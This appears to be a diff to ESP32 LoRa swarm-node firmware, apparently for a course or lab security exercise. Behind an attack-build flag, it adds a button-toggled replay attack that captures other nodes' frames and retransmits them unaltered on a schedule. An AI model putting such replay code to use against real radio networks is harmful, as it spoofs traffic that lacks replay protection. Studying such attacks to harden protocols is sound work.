@@ -26,6 +26,7 @@
 #include "esp_random.h"
 #include "esp_task_wdt.h"
 #include "esp_timer.h"
+#include "driver/gpio.h"
 #include "airtime.h"
 #include "config.h"
 #include "logger.h"
@@ -71,6 +72,20 @@ static struct {
     uint32_t tx, skip, no_time, tx_err, rx, rej, log_hidden, table_full;
     uint64_t air_us;               // measured time on air
 } s_n;
+
+#if CONFIG_CW1_ATTACK_BUILD
+// Replay attack: record one frame heard on air and retransmit it on its own
+// schedule, on top of the node's ordinary broadcast (both share the budget). The
+// attacker stays a normal, visible swarm member; only the replay is the attack.
+static uint8_t  s_capture[PACKET_BYTES];   // the last well-formed frame from another node
+static uint16_t s_capture_seq;
+static bool     s_have_capture;
+static bool     s_attack_active;           // toggled by the BOOT button
+static uint32_t s_attack_sent;
+static bool     s_btn_up = true;           // BOOT button released (GPIO0 pulled up)
+static int64_t  s_next_replay_us;          // when the next replay is due
+static bool     s_tx_is_replay;            // the transmission in progress is a replay
+#endif
 
 // ---- Interrupt ---------------------------------------------------------------
 
@@ -329,6 +344,29 @@ static void handle_packet(const uint8_t *buf, size_t len, int16_t err, float rss
     update_table(&p, now, rssi, snr);
 }
 
+#if CONFIG_CW1_ATTACK_BUILD
+// Keep the most recent well-formed frame from another node of our team, to
+// replay it later. The tag is not checked and the bytes are never altered: the
+// attacker resends exactly what it heard, so it needs no key.
+static void attack_capture(const uint8_t *buf, size_t len)
+{
+    if (len != PACKET_BYTES) return;
+    if (buf[PACKET_OFS_VERSION] != PACKET_VERSION) return;
+    if (buf[PACKET_OFS_TEAM] != TEAM_ID) return;
+    if (memcmp(buf + PACKET_OFS_NODE, node_id(), 6) == 0) return;   // our own
+    uint16_t seq = (uint16_t)((buf[9] << 8) | buf[10]);
+    bool note = !s_have_capture || seq != s_capture_seq;
+    memcpy(s_capture, buf, PACKET_BYTES);
+    s_capture_seq = seq;
+    s_have_capture = true;
+    if (note) {
+        char from[13];
+        id_to_hex(buf + PACKET_OFS_NODE, from);
+        log_line("ATTACK", "event=capture from=%s seq=%u", from, seq);
+    }
+}
+#endif
+
 static void receive_packet(int64_t now)
 {
     static uint8_t buf[RADIOLIB_SX127X_MAX_PACKET_LENGTH];
@@ -338,6 +376,9 @@ static void receive_packet(int64_t now)
     float rssi = s_lora.getRSSI();
     float snr = s_lora.getSNR();
     enter_rx();   // listen again before spending time on this packet
+#if CONFIG_CW1_ATTACK_BUILD
+    if (err == RADIOLIB_ERR_NONE) attack_capture(buf, len);
+#endif
     handle_packet(buf, len, err, rssi, snr, now);
 }
 
@@ -369,6 +410,27 @@ static int64_t bcast_delay_us()
     return BCAST_INTERVAL_MS * 1000LL + jitter_us;
 }
 
+// Load `frame` and start the transmitter: two steps, so the measured airtime
+// does not include loading it. The airtime must already be spent and s_tx_toa_us
+// set. On success moves to TX and returns true; on failure resets the radio.
+static bool launch_tx(const uint8_t frame[PACKET_BYTES])
+{
+    RadioModeConfig_t cfg = {};
+    cfg.transmit.data = (uint8_t *)frame;
+    cfg.transmit.len = PACKET_BYTES;
+    int16_t err = s_lora.stageMode(RADIOLIB_RADIO_MODE_TX, &cfg);
+    s_tx_start_us = esp_timer_get_time();
+    if (err == RADIOLIB_ERR_NONE) err = s_lora.launchMode();
+    if (err != RADIOLIB_ERR_NONE) {
+        s_n.tx_err++;
+        radio_down("start_tx", err, RADIO_RETRY_MS);
+        return false;
+    }
+    s_state = TX;
+    s_tx_deadline_us = s_tx_start_us + 2 * (int64_t)s_tx_toa_us;
+    return true;
+}
+
 static void start_broadcast(int64_t now)
 {
     s_next_bcast_us = now + bcast_delay_us();
@@ -398,23 +460,37 @@ static void start_broadcast(int64_t now)
         return;
     }
 
-    // Load the packet, then start the transmitter: two steps, so that the
-    // measured airtime does not include loading it.
-    RadioModeConfig_t cfg = {};
-    cfg.transmit.data = frame;
-    cfg.transmit.len = sizeof(frame);
-    int16_t err = s_lora.stageMode(RADIOLIB_RADIO_MODE_TX, &cfg);
-    s_tx_start_us = esp_timer_get_time();
-    if (err == RADIOLIB_ERR_NONE) err = s_lora.launchMode();
-    if (err != RADIOLIB_ERR_NONE) {
-        s_n.tx_err++;
-        radio_down("start_tx", err, RADIO_RETRY_MS);
-        return;
-    }
-    s_state = TX;
-    s_tx_deadline_us = s_tx_start_us + 2 * (int64_t)s_tx_toa_us;
+    // Load the packet and start the transmitter (launch_tx).
+    if (!launch_tx(frame)) return;
     log_packet(frame);   // while it is being sent, so logging does not delay it
 }
+
+#if CONFIG_CW1_ATTACK_BUILD
+// The replay attack, on its own schedule and on top of the node's ordinary
+// broadcast above. Both share the airtime budget (HW-14), so the bucket throttles
+// whichever send has no credit and the two together never exceed 1 %. The replay
+// flag lets end_broadcast report the result as ATTACK rather than TX.
+static void start_replay(int64_t now)
+{
+    s_next_replay_us = now + ATTACK_INTERVAL_MS * 1000LL;
+
+    if (!s_attack_active || !s_have_capture) return;   // armed-idle, or nothing captured yet
+
+    s_tx_toa_us = s_lora.getTimeOnAir(LORA_PACKET_BYTES);
+    if (!airtime_try_spend(&s_budget, now, s_tx_toa_us)) {
+        s_n.skip++;
+        log_line("SKIP", "at=replay need_us=%lu credit_us=%.0f", (unsigned long)s_tx_toa_us,
+                 airtime_credit_us(&s_budget, now));
+        return;
+    }
+
+    uint8_t frame[PACKET_BYTES];
+    memcpy(frame, s_capture, PACKET_BYTES);
+    s_tx_seq = s_capture_seq;
+    s_tx_is_replay = true;
+    if (!launch_tx(frame)) s_tx_is_replay = false;   // end_broadcast never runs on failure
+}
+#endif
 
 // The packet has left (ok), or DIO0 never said so (!ok)
 static void end_broadcast(int64_t end_us, bool ok)
@@ -423,6 +499,15 @@ static void end_broadcast(int64_t end_us, bool ok)
     s_n.air_us += air_us;   // counted either way: the transmitter may have been on
     if (ok) s_n.tx++; else s_n.tx_err++;
 
+#if CONFIG_CW1_ATTACK_BUILD
+    if (s_tx_is_replay) {
+        s_tx_is_replay = false;
+        s_attack_sent++;
+        log_line("ATTACK", "event=tx seq=%u ok=%d toa_us=%lu air_us=%lu credit_ms=%.0f",
+                 s_tx_seq, ok, (unsigned long)s_tx_toa_us, (unsigned long)air_us,
+                 airtime_credit_us(&s_budget, esp_timer_get_time()) / 1000);
+    } else
+#endif
     log_line("TX", "seq=%u len=%d ok=%d toa_us=%lu air_us=%lu gap_ms=%lld credit_ms=%.0f",
              s_tx_seq, LORA_PACKET_BYTES, ok, (unsigned long)s_tx_toa_us, (unsigned long)air_us,
              s_prev_tx_start_us ? (s_tx_start_us - s_prev_tx_start_us) / 1000 : 0LL,
@@ -468,6 +553,38 @@ static int64_t wait_for_event(int64_t until_us)
     return now - (uint32_t)((uint32_t)now - stamp);   // back to 64 bits
 }
 
+#if CONFIG_CW1_ATTACK_BUILD
+static void attack_set_active(bool on)
+{
+    if (on == s_attack_active) return;
+    s_attack_active = on;
+    if (on) log_line("ATTACK", "event=start kind=replay have=%d cap_seq=%u",
+                     s_have_capture, s_capture_seq);
+    else    log_line("ATTACK", "event=stop kind=replay sent=%lu", (unsigned long)s_attack_sent);
+}
+
+static void attack_button_init(void)
+{
+    gpio_config_t io = {};
+    io.pin_bit_mask = 1ULL << PIN_BOOT_BUTTON;
+    io.mode = GPIO_MODE_INPUT;
+    io.pull_up_en = GPIO_PULLUP_ENABLE;
+    gpio_config(&io);
+#if CONFIG_CW1_ATTACK_AUTOSTART
+    attack_set_active(true);
+#endif
+}
+
+// The BOOT button pulls GPIO0 low while held. Toggle on the press edge; the
+// radio loop polls at most every RADIO_WAIT_MS, which also debounces it.
+static void attack_poll_button(void)
+{
+    bool up = gpio_get_level((gpio_num_t)PIN_BOOT_BUTTON) != 0;
+    if (s_btn_up && !up) attack_set_active(!s_attack_active);
+    s_btn_up = up;
+}
+#endif
+
 static void radio_io_task(void *arg)
 {
     ESP_ERROR_CHECK(esp_task_wdt_add(NULL));
@@ -478,6 +595,10 @@ static void radio_io_task(void *arg)
     int64_t next_nbr_us = now + NB_LOG_PERIOD_MS * 1000LL;
     airtime_init(&s_budget, now);
     s_next_bcast_us = now + bcast_delay_us();   // jittered too: boards may boot together
+#if CONFIG_CW1_ATTACK_BUILD
+    s_next_replay_us = now + ATTACK_INTERVAL_MS * 1000LL;
+    attack_button_init();
+#endif
     radio_up();
 
     while (1) {
@@ -485,6 +606,9 @@ static void radio_io_task(void *arg)
                                           s_state == TX   ? s_tx_deadline_us : s_next_bcast_us);
         esp_task_wdt_reset();
         now = esp_timer_get_time();
+#if CONFIG_CW1_ATTACK_BUILD
+        attack_poll_button();
+#endif
         bool dio0 = s_state != DOWN && gpio_get_level((gpio_num_t)PIN_LORA_DIO0);
 
         if (s_state == DOWN) {
@@ -502,6 +626,10 @@ static void radio_io_task(void *arg)
 
         // After any packet that was waiting, so a due broadcast never destroys it
         if (s_state == RX && now >= s_next_bcast_us) start_broadcast(now);
+#if CONFIG_CW1_ATTACK_BUILD
+        // Separate schedule; only one transmits per pass (the other sees TX state)
+        if (s_state == RX && now >= s_next_replay_us) start_replay(now);
+#endif
 
         // After receiving, so a neighbour whose packet was waiting is not lost
         expire_neighbours(now);
